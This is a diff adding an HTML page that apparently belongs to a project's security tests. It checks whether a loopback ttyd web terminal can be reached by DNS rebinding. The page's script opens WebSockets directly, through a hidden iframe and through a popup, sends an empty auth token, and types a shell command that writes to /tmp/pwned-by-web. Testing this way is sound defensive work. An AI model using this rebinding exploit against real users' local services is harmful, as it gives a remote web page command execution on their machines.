@@ -1,0 +1,70 @@
+<!doctype html>
+<!-- DNS rebinding page for security.test.sh: once rebind.test points at
+     127.0.0.1, its own origin (rebind.test:2222) is the loopback ttyd. It
+     tries a WebSocket from this page, and one from a same-origin frame that
+     ttyd itself served, and types a command into the terminal. -->
+<meta charset="utf-8">
+<title>rebind test</title>
+<body style="font: 20px sans-serif">
+<h1>rebind.test</h1>
+<button id="go" style="font-size:32px;padding:8px 40px">Continue</button>
+<pre id="log"></pre>
+<script>
+// newest first, so the screenshot shows the latest tries
+const log = (s) => { const l = document.getElementById("log"); l.textContent = new Date().toISOString().slice(11, 19) + " " + s + "\n" + l.textContent; };
+const enc = new TextEncoder();
+const CMD = "id > /tmp/pwned-by-web; exit\r";
+let tries = 0;
+
+function attack(WS, how) {
+  let ws;
+  try { ws = new WS("ws://" + location.host + "/ws", ["tty"]); } catch (e) { log(how + ": " + e); return; }
+  ws.binaryType = "arraybuffer";
+  ws.onopen = () => {
+    log(how + ": connected to " + location.host);
+    ws.send(enc.encode(JSON.stringify({ AuthToken: "", columns: 80, rows: 24 })));
+    // a login prompt (several accounts) would swallow this; one account gets bash
+    setTimeout(() => { ws.send(enc.encode("0" + CMD)); log(how + ": command sent"); }, 1500);
+  };
+  ws.onerror = () => log(how + ": refused");
+}
+
+function frame() {
+  // After the move, "/" on this origin is ttyd's own page; a frame of it is
+  // same-origin, so the page can use the frame's WebSocket
+  const f = document.createElement("iframe");
+  f.src = "/?" + tries;
+  f.style = "width:1px;height:1px;border:0";
+  f.onload = () => {
+    try {
+      const w = f.contentWindow;
+      if (w.document.title.includes("rebind")) return;  // still the attacker's server
+      log("frame: loaded " + (w.document.title || w.location.href));
+      attack(w.WebSocket, "frame");
+    } catch (e) { log("frame: blocked (" + e.name + ")"); }
+  };
+  document.body.appendChild(f);
+}
+
+// A click (the user's) may open a window: after the move "/" in it is ttyd's
+// own page, a top-level document on 127.0.0.1 that this page can script
+document.getElementById("go").onclick = () => {
+  const w = window.open("/?popup", "_blank");
+  log("popup: opened");
+  const wait = setInterval(() => {
+    try {
+      if (!w.document.querySelector(".xterm")) return;   // ttyd's terminal is up
+      clearInterval(wait);
+      log("popup: loaded " + w.document.title);
+      attack(w.WebSocket, "popup");
+    } catch (e) { clearInterval(wait); log("popup: blocked (" + e.name + ")"); }
+  }, 500);
+};
+
+setInterval(() => {
+  tries++;
+  document.title = "rebind try " + tries;
+  attack(WebSocket, "page");
+  if (tries % 3 === 0) frame();
+}, 5000);
+</script>
